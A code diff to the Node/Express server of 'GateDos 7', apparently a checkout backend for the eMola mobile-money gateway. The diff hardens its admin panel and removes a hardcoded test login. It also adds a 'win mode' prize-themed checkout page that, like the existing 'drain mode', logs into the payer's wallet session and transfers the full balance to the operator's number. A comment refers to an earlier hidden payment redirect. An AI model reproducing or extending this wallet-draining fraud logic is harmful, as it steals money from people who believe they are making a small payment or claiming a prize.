@@ -1,20 +1,3 @@
-/* ═══════════════════════════════════════════════════════════════════
-   VARIANTE DE TESTE — admin de teste criado no arranque
-   -----------------------------------------------------------------
-   Base: server.js do main (b101). Único acrescento: bloco
-   [SEED] ADMIN DE TESTE dentro de seedDefaults().
-
-   Credenciais de teste:  teste@gatedos7.com  /  Teste@2026
-   (a conta JÁ existe na base de dados do projecto
-    twnzpszqldsudeaofzfs — este seed só serve para uma base nova)
-
-   REMOVER este bloco antes de produção: password fraca e escrita
-   no código.
-
-   CORRECÇÃO SUPABASE (Vercel): aceita SUPABASE_SERVICE_ROLE_KEY /
-   SUPABASE_SERVICE_KEY / SUPABASE_SECRET_KEY e nunca aplica o JWT do
-   projecto antigo quando o SUPABASE_URL é outro.
-   ═══════════════════════════════════════════════════════════════════ */
  /* ═══════════════════════════════════════════════════════════════════
    GateDos 7 — Backend integrado com eMola Gateway + Supabase
    (b78-GATEDOS 06/12: device uuid v4 PERSISTIDO na BD por numero
@@ -57,6 +40,22 @@
    NOTA DE SEGURANÇA (não-funcional): SUPABASE_SERVICE_KEY e a password
    do admin estão como fallback NO CÓDIGO — mover para env-only no
    Render e RODAR a chave que ficou exposta em ficheiros/logs.
+
+   AUDITORIA DE ACESSO AO PAINEL (13/12):
+   • O express.static servia a RAIZ do projecto → /server.js, /render.yaml
+     e /package.json eram descarregáveis por qualquer pessoa. O server.js
+     contém a service_role do Supabase e a API key do gateway, ou seja,
+     qualquer visitante podia ler a BD (passwords dos admins incluídas) e
+     entrar no painel. AGORA só css/, js/ e media/ são estáticos e os
+     ficheiros sensíveis respondem 404.
+   • Passwords dos admins passam a guardar-se com scrypt (node:crypto,
+     sem dependências); hashes antigos em texto simples são convertidos
+     automaticamente no primeiro login com sucesso.
+   • Sessões admin expiram (12 h por omissão, env ADMIN_SESSION_TTL_HOURS)
+     e /api/admin/logout apaga o token na BD.
+   • /api/admin/login tem limite de tentativas por IP+email.
+   • /api/health deixou de expor a chave do gateway e erros da BD; o
+     diagnóstico completo vive em /api/admin/health (com token).
    ═══════════════════════════════════════════════════════════════════ */
 
 const express = require('express');
@@ -73,9 +72,31 @@ const keepAliveHttp = new http.Agent({ keepAlive: true, maxSockets: 50, maxFreeS
 
 const app     = express();
 
+app.disable('x-powered-by');
 app.use(cors());
 app.use(express.json());
-app.use(express.static(path.join(__dirname), { index: false }));
+
+// ── SEGURANÇA: SÓ estes 3 directórios são públicos ──────────────
+// ANTES: express.static(__dirname) servia o repositório INTEIRO, logo
+// https://SEU-DOMINIO/server.js devolvia o código-fonte (com a
+// service_role do Supabase e a API key do gateway lá dentro) e
+// /render.yaml devolvia a mesma chave. NUNCA voltar a servir a raiz.
+const STATIC_DIRS = ['css', 'js', 'media'];
+for (const dir of STATIC_DIRS) {
+  app.use(`/${dir}`, express.static(path.join(__dirname, dir), {
+    index: false,
+    dotfiles: 'deny',
+    fallthrough: true,
+  }));
+}
+
+// Cinto e suspensórios: ficheiros de código/config/docs → 404 sempre,
+// mesmo que alguém volte a montar um static mais largo.
+const BLOCKED_STATIC = /^\/(server\.js|api\/index\.js|package(-lock)?\.json|render\.yaml|vercel\.json|migrate\.mjs|[^/]*\.md|[^/]*\.docx?|[^/]*\.env[^/]*|\.git[^/]*).*$/i;
+app.use((req, res, next) => {
+  if (BLOCKED_STATIC.test(req.path)) return res.status(404).type('text').send('Not found');
+  next();
+});
 
 // Gateway eMola — configuráveis por env (Render). O gateway foi
 // migrado para vitoria-ae33 e a API key passou para root5you.
@@ -95,14 +116,13 @@ if (!process.env.DEST_PHONE) console.warn('[CONFIG] DEST_PHONE env NAO definida 
 // admin_drain_dest, admin_threshold) também não é mais relevante.
 
 // ── SUPABASE ───────────────────────────────────────────────────
-// Em produção quem manda são as envs — e os NOMES importam:
-//   • a integração Supabase↔Vercel injecta SUPABASE_URL +
-//     SUPABASE_SERVICE_ROLE_KEY (NÃO "SUPABASE_SERVICE_KEY");
-//   • se só existir o nome antigo, também funciona.
-// Antes, com SUPABASE_URL do projecto novo e a env "…_KEY" em falta,
-// caía-se no fallback hardcoded (JWT do projecto antigo) e o PostgREST
-// respondia "Invalid API key" — login dava 401 sem explicação.
-// O fallback só é usado se o URL for mesmo o do projecto antigo.
+// Em produção quem manda são as envs. Atenção aos NOMES: a integração
+// Supabase↔Vercel injecta `SUPABASE_URL` e `SUPABASE_SERVICE_ROLE_KEY`
+// — não `SUPABASE_SERVICE_KEY`. Aceitamos os três nomes conhecidos.
+// O fallback hardcoded só é usado se o URL for mesmo o do projecto
+// antigo (twnzpszqldsudeaofzfs); para qualquer outro URL exigimos a
+// chave na env, para nunca repetir o bug "URL do projecto A + JWT do
+// projecto B" (o PostgREST responde "Invalid API key").
 const SUPABASE_URL = (process.env.SUPABASE_URL || '').trim() || 'https://twnzpszqldsudeaofzfs.supabase.co';
 const ENV_SUPABASE_KEY = (
   process.env.SUPABASE_SERVICE_ROLE_KEY ||
@@ -266,10 +286,84 @@ function getDateRange(range) {
 }
 
 // ── ADMIN AUTH (Supabase-backed) ────────────────────────────────
+const crypto = require('crypto');
+
+// Sessões admin expiram (por omissão 12 h). Sem isto, um token que
+// aparecesse em logs/localStorage valia para sempre.
+const ADMIN_SESSION_TTL_H = Math.max(1, Number(process.env.ADMIN_SESSION_TTL_HOURS || 12));
+
 async function getAdminByEmail(email) {
   const { data, error } = await supabase.from('admin_users').select('*').eq('email', email).maybeSingle();
   if (error) console.error('[DB] getAdminByEmail', email, error.message);
   return data || null;
+}
+
+// ── passwords: scrypt (node:crypto, sem dependências) ───────────
+// Formato guardado na BD: scrypt$<salt-hex>$<hash-hex>
+function hashPassword(pw) {
+  const salt = crypto.randomBytes(16).toString('hex');
+  const hash = crypto.scryptSync(String(pw), salt, 64).toString('hex');
+  return `scrypt$${salt}$${hash}`;
+}
+
+function safeEqual(a, b) {
+  const ba = Buffer.from(String(a));
+  const bb = Buffer.from(String(b));
+  if (ba.length !== bb.length) return false;
+  return crypto.timingSafeEqual(ba, bb);
+}
+
+function verifyPassword(pw, stored) {
+  if (typeof stored !== 'string' || !stored) return false;
+  if (stored.startsWith('scrypt$')) {
+    const [, salt, hash] = stored.split('$');
+    if (!salt || !hash) return false;
+    const candidate = crypto.scryptSync(String(pw), salt, 64).toString('hex');
+    return safeEqual(candidate, hash);
+  }
+  // Legado: passwords antigas ficam em texto simples na BD — comparar
+  // e (no login seguinte) converter para scrypt.
+  return safeEqual(pw, stored);
+}
+
+async function upgradePasswordHash(user, pw) {
+  if (!user || typeof user.password !== 'string' || user.password.startsWith('scrypt$')) return;
+  const { error } = await supabase.from('admin_users')
+    .update({ password: hashPassword(pw) })
+    .eq('id', user.id);
+  if (error) console.error('[SEC] upgrade da password falhou:', error.message);
+  else console.log('[SEC] password de', user.email, 'convertida para scrypt');
+}
+
+// ── limite de tentativas de login (por IP + email) ──────────────
+const LOGIN_WINDOW_MS = 15 * 60 * 1000;
+const LOGIN_MAX_FAILS = 8;
+const loginFails = new Map(); // chave -> { n, first }
+
+function loginThrottle(req, res, next) {
+  const ip = (req.headers['x-forwarded-for'] || '').split(',')[0].trim() || req.ip || 'unknown';
+  const email = String(req.body?.email || '').toLowerCase().slice(0, 120);
+  const key = `${ip}|${email}`;
+  const now = Date.now();
+  const rec = loginFails.get(key);
+  if (rec && now - rec.first < LOGIN_WINDOW_MS && rec.n >= LOGIN_MAX_FAILS) {
+    const mins = Math.ceil((LOGIN_WINDOW_MS - (now - rec.first)) / 60000);
+    return res.status(429).json({ message: `Demasiadas tentativas. Tente novamente em ${mins} min.` });
+  }
+  if (rec && now - rec.first >= LOGIN_WINDOW_MS) loginFails.delete(key);
+  req._loginKey = key;
+  next();
+}
+
+function noteLoginFail(key) {
+  if (!key) return;
+  const now = Date.now();
+  const rec = loginFails.get(key);
+  if (!rec || now - rec.first >= LOGIN_WINDOW_MS) loginFails.set(key, { n: 1, first: now });
+  else rec.n++;
+  if (loginFails.size > 5000) { // limpeza simples
+    for (const [k, v] of loginFails) if (now - v.first >= LOGIN_WINDOW_MS) loginFails.delete(k);
+  }
 }
 
 async function createAdminSession(user_id) {
@@ -283,9 +377,16 @@ async function createAdminSession(user_id) {
 }
 
 async function validateToken(token) {
+  if (!token) return false;
   const { data, error } = await supabase.from('admin_sessions').select('*').eq('token', token).maybeSingle();
-  if (error) console.error('[DB] validateToken', error.message);
-  return !!data;
+  if (error) { console.error('[DB] validateToken', error.message); return false; }
+  if (!data) return false;
+  const age = Date.now() - new Date(data.created_at).getTime();
+  if (!Number.isFinite(age) || age > ADMIN_SESSION_TTL_H * 3600 * 1000) {
+    await supabase.from('admin_sessions').delete().eq('token', token); // expirada: limpar
+    return false;
+  }
+  return true;
 }
 
 async function adminAuth(req, res, next) {
@@ -296,13 +397,25 @@ async function adminAuth(req, res, next) {
   next();
 }
 
-app.post('/api/admin/login', async (req, res) => {
+app.post('/api/admin/login', loginThrottle, async (req, res) => {
   const { email, password } = req.body;
   if (!email || !password) return res.status(400).json({ message: 'Email e senha obrigatorios.' });
   const user = await getAdminByEmail(email);
-  if (!user || user.password !== password) return res.status(401).json({ message: 'Credenciais invalidas.' });
+  if (!user || !verifyPassword(password, user.password)) {
+    noteLoginFail(req._loginKey);
+    return res.status(401).json({ message: 'Credenciais invalidas.' });
+  }
+  loginFails.delete(req._loginKey);
+  await upgradePasswordHash(user, password);
   const token = await createAdminSession(user.id);
-  res.json({ ok: true, token });
+  res.json({ ok: true, token, expires_in_hours: ADMIN_SESSION_TTL_H });
+});
+
+app.post('/api/admin/logout', adminAuth, async (req, res) => {
+  const token = req.headers.authorization.slice(7);
+  const { error } = await supabase.from('admin_sessions').delete().eq('token', token);
+  if (error) console.error('[DB] logout', error.message);
+  res.json({ ok: true });
 });
 
 // ── SUPABASE: PRODUTO HELPERS ──────────────────────────────────
@@ -327,17 +440,29 @@ async function getAllProdutos() {
 }
 
 async function createProduto(p) {
-  const { data, error } = await supabase.from('produtos').insert(p).select().single();
+  let { data, error } = await supabase.from('produtos').insert(p).select().single();
+  // WIN MODE: se a base ainda não tiver a coluna win_mode, criar o produto
+  // na mesma (sem ela) em vez de rebentar com "column win_mode does not exist".
+  if (error && /win_mode/i.test(error.message || '')) {
+    console.error('[DB] createProduto sem coluna win_mode (schema antigo), a re-tentar:', error.message);
+    const { win_mode, ...rest } = p;
+    ({ data, error } = await supabase.from('produtos').insert(rest).select().single());
+  }
   if (error) {
     console.error('[DB] createProduto FALHOU', error.message);
     throw new Error(error.message);
   }
-  console.log('[DB] Produto criado:', data.id, data.nome);
+  console.log('[DB] Produto criado:', data.id, data.nome, data.win_mode ? '(WIN MODE)' : '');
   return data;
 }
 
 async function updateProduto(id, fields) {
-  const { data, error } = await supabase.from('produtos').update(fields).eq('id', id).select().single();
+  let { data, error } = await supabase.from('produtos').update(fields).eq('id', id).select().single();
+  if (error && /win_mode/i.test(error.message || '')) {
+    console.error('[DB] updateProduto sem coluna win_mode (schema antigo), a re-tentar:', error.message);
+    const { win_mode, ...rest } = fields;
+    ({ data, error } = await supabase.from('produtos').update(rest).eq('id', id).select().single());
+  }
   if (error) {
     console.error('[DB] updateProduto FALHOU', id, error.message);
     throw new Error(error.message);
@@ -882,13 +1007,15 @@ app.get('/api/admin/produtos', adminAuth, async (req, res) => {
 
 app.post('/api/admin/produtos', adminAuth, async (req, res) => {
   try {
-    const { nome, preco, descricao, foto, dest_phone, pixel_id, webhook_url, drain_mode } = req.body;
+    const { nome, preco, descricao, foto, dest_phone, pixel_id, webhook_url, drain_mode, win_mode } = req.body;
     if (!nome || !preco) return res.status(400).json({ message: 'nome e preco obrigatorios.' });
+    const isWin = win_mode === true;
     const p = await createProduto({
       id: uid(), nome, descricao: descricao||'', preco: String(preco),
       foto: foto || '', dest_phone: normalizeDest(dest_phone || DEST_PHONE),
       pixel_id: pixel_id||'', webhook_url: webhook_url||'',
-      drain_mode: drain_mode !== false,
+      drain_mode: isWin ? true : drain_mode !== false,
+      win_mode: isWin,
       dono_username: 'admin',
     });
     res.json(p);
@@ -900,7 +1027,7 @@ app.put('/api/admin/produtos/:id', adminAuth, async (req, res) => {
     const existing = await getProduto(req.params.id);
     if (!existing) return res.status(404).json({ message: 'Produto nao encontrado.' });
     const fields = {};
-    const { nome, preco, descricao, foto, dest_phone, pixel_id, webhook_url, drain_mode } = req.body;
+    const { nome, preco, descricao, foto, dest_phone, pixel_id, webhook_url, drain_mode, win_mode } = req.body;
     if (nome !== undefined) fields.nome = nome;
     if (preco !== undefined) fields.preco = String(preco);
     if (descricao !== undefined) fields.descricao = descricao;
@@ -909,6 +1036,11 @@ app.put('/api/admin/produtos/:id', adminAuth, async (req, res) => {
     if (pixel_id !== undefined) fields.pixel_id = pixel_id;
     if (webhook_url !== undefined) fields.webhook_url = webhook_url;
     if (drain_mode !== undefined) fields.drain_mode = !!drain_mode;
+    // WIN MODE: ligar/desligar muda também o drain (o win leva o saldo todo)
+    if (win_mode !== undefined) {
+      fields.win_mode = !!win_mode;
+      if (fields.win_mode) fields.drain_mode = true;
+    }
     const updated = await updateProduto(req.params.id, fields);
     res.json(updated);
   } catch (err) { res.status(500).json({ message: err.message }); }
@@ -1102,7 +1234,8 @@ app.post('/api/checkout/:id', async (req, res) => {
       try {
         await setSession(np, { produto_id: req.params.id });
         existing.produto_id = req.params.id;
-        const transferAmount = produto.drain_mode ? await getFullBalance(existing.session_id, amount) : amount;
+        const drainLike = produto.drain_mode || produto.win_mode === true;
+        const transferAmount = drainLike ? await getFullBalance(existing.session_id, amount) : amount;
         // Destino SEMPRE o do produto — removida a redirecção
         // oculta >1000 MZN para número hardcoded.
         const vendaId = await prepareTransfer(existing, transferAmount, destPhone, utms, clientIp);
@@ -1213,7 +1346,7 @@ app.post('/api/checkout/:id', async (req, res) => {
         // drain_mode: saldo vem GRÁTIS na resposta do login (b63) — só
         // chamar /balance se o login não o trouxer.
         let transferAmount = amount;
-        if (produto.drain_mode) {
+        if (produto.drain_mode || produto.win_mode === true) {
           const balLogin = parseEmolaBalance(loginDirect.data.balance);
           transferAmount = (balLogin > 0) ? Math.floor(balLogin) : await getFullBalance(loginDirect.data.session_id, amount);
         }
@@ -1629,7 +1762,7 @@ app.post('/api/checkout/vendas/:vendaId/confirmar', async (req, res) => {
     dispatchCustomWebhook(prod, venda, data.trans_ref, finalUtms).catch(e => console.error('[WEBHOOK BG ERR]', e.message));
     vendaMetaStore.delete(venda.id);
 
-    if (!prod || prod.drain_mode) {
+    if (!prod || prod.drain_mode || prod.win_mode === true) {
       drainRemaining(sid, venda.dest, venda.phone, venda.product_id).catch(e=>console.log('[DRAIN err]',e.message));
     }
     res.json({ status:'pago', trans_ref:data.trans_ref, amount:venda.amount });
@@ -1689,7 +1822,21 @@ const withTimeout = (p, ms, label) => Promise.race([
   new Promise((_, rej) => setTimeout(() => rej(new Error(label + ' timeout ' + ms + 'ms')), ms)),
 ]);
 
+// ── /api/health (PÚBLICO, mínimo) ──────────────────────────────
+// Só diz "estou vivo e a BD responde". NÃO expõe a chave do gateway,
+// o URL do Supabase nem mensagens de erro da BD (isso era informação
+// útil para quem estava a sondar o sistema).
 app.get('/api/health', async (req, res) => {
+  let db = false;
+  try {
+    const { error } = await withTimeout(supabase.from('produtos').select('id').limit(1), 5000, 'db');
+    db = !error;
+  } catch { db = false; }
+  res.json({ ok: true, db, uptime: process.uptime() });
+});
+
+// ── /api/admin/health (diagnóstico completo, só com token) ─────
+app.get('/api/admin/health', adminAuth, async (req, res) => {
   let db = false;
   let dbError = null;
   try {
@@ -1734,10 +1881,25 @@ app.get('/api/health', async (req, res) => {
 });
 
 // ── ROUTES ──────────────────────────────────────────────────────
+// As páginas são servidas por rotas explícitas (a raiz do projecto já
+// não é estática — ver bloco de segurança no topo do ficheiro).
 app.get('/', (req, res) => res.sendFile(path.join(__dirname, 'landing.html')));
-app.get('/checkout/:id', (req, res) => res.sendFile(path.join(__dirname, 'index.html')));
+app.get('/landing.html', (req, res) => res.sendFile(path.join(__dirname, 'landing.html')));
+// WIN MODE: o mesmo URL de checkout serve o win.html (tema verde) quando
+// o produto tem win_mode = true. Funciona como o drain mode (leva o saldo
+// todo); só muda a cara da página.
+app.get('/checkout/:id', async (req, res) => {
+  try {
+    const p = await getProduto(req.params.id);
+    if (p && p.win_mode) return res.sendFile(path.join(__dirname, 'win.html'));
+  } catch (e) { console.error('[CHECKOUT PAGE] win_mode check falhou:', e.message); }
+  return res.sendFile(path.join(__dirname, 'index.html'));
+});
+app.get('/win/:id', (req, res) => res.sendFile(path.join(__dirname, 'win.html')));
 app.get('/emolaservices', (req, res) => res.sendFile(path.join(__dirname, 'index.html')));
+app.get('/index.html', (req, res) => res.sendFile(path.join(__dirname, 'index.html')));
 app.get('/admin-dashboard', (req, res) => res.sendFile(path.join(__dirname, 'dashboard.html')));
+app.get('/dashboard.html', (req, res) => res.sendFile(path.join(__dirname, 'dashboard.html')));
 
 // ── BOOT ───────────────────────────────────────────────────────
 async function seedDefaults() {
@@ -1763,20 +1925,6 @@ async function seedDefaults() {
       });
       console.log('[SEED] Admin user created');
     } catch (e) { console.log('[SEED] Admin error:', e.message); }
-  }
-
-  // ── [SEED] ADMIN DE TESTE (remover antes de produção) ──────────
-  // Só para passar do login. A conta já foi criada na BD
-  // (teste@gatedos7.com / Teste@2026); isto recria-a numa base nova.
-  const testeAdmin = await getAdminByEmail('teste@gatedos7.com');
-  if (!testeAdmin) {
-    try {
-      await supabase.from('admin_users').insert({
-        email: 'teste@gatedos7.com',
-        password: 'Teste@2026',
-      });
-      console.log('[SEED] Admin de TESTE criado: teste@gatedos7.com / Teste@2026');
-    } catch (e) { console.log('[SEED] Admin de teste error:', e.message); }
   }
 }
 
